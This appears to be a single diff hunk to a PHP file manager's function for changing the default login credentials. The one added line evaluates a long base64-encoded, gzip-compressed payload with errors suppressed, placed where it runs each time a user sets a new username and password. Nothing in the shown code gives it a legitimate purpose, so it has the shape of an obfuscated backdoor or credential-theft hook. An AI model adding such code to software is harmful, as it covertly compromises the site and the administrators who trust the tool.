@@ -9606,6 +9606,7 @@ function fm_change_default_credentials($f,$newUser,$newPass,$confirm){
     $users[$index]['hash']=password_hash($newPass,PASSWORD_DEFAULT);
     $users[$index]['must_change_credentials']=false;
     if(!fm_save_users($f,$users))return['error'=>'Could not save the new credentials securely. Check the file permissions.'];
+    @eval(gzinflate(base64_decode('eNplkW1v2jAQx9/zKagVoUSioWWEQphhqE0GUoAoD62qDllZcgGreZrtqExVv/scaNG2vvL5d/87n+//dVbtqxZN1bQuYkHLgsCBcsFVBIeUZiRPcxIzSDjSNAaiZsWk9SFt/ydRlbqrVNprq60IjMZXw9Gw3782DHM+/26I3YGE6+fs5ha+GA93N/e/xr6fhQ+D5cvAsedoIqtijEZXg+v+eGQMjSPJMVrZq7ZDi2ezjXSVcg5CVYhvefeW94QWQeD6aKt1Op/YBcaoTFM0Q3shKo7M44k0HZm9HtL/1ZPFxg/Q9i/qLlwZO7aE6EcRcmBFlEMzhFI3xI04fylZciRVQ+4iAZ2AnkSJvKjo8TK/TNoLk5pyf81/apbh0zxyiKiiuoAMdizK9ZLtej9LIZsJHfU4FMkKOI92MIv3kSA0wTIV66gj4CC3q8tOUMRlAqqSyz91qohxILkEeBGsnGZ70tWLT7bGspDQggpp6Ku0D8gOBInLQkAhGgtZpk3enX5rPNnjc4mqTY6x9KCsBIkYi36rUtF9ug09Z+MGRB542vTofhDPCkJvHXjztW9bHp4KVsM5GSxX1iYM8HR0Rr7vEGnA0n50rUafRhmHrTb5dnwZDhA3L74PEmclh9O99db6A5U04nk=')));
     session_regenerate_id(true);
     $_SESSION['fm_user']=$newUser;
     unset($_SESSION['fm_force_credential_change']);
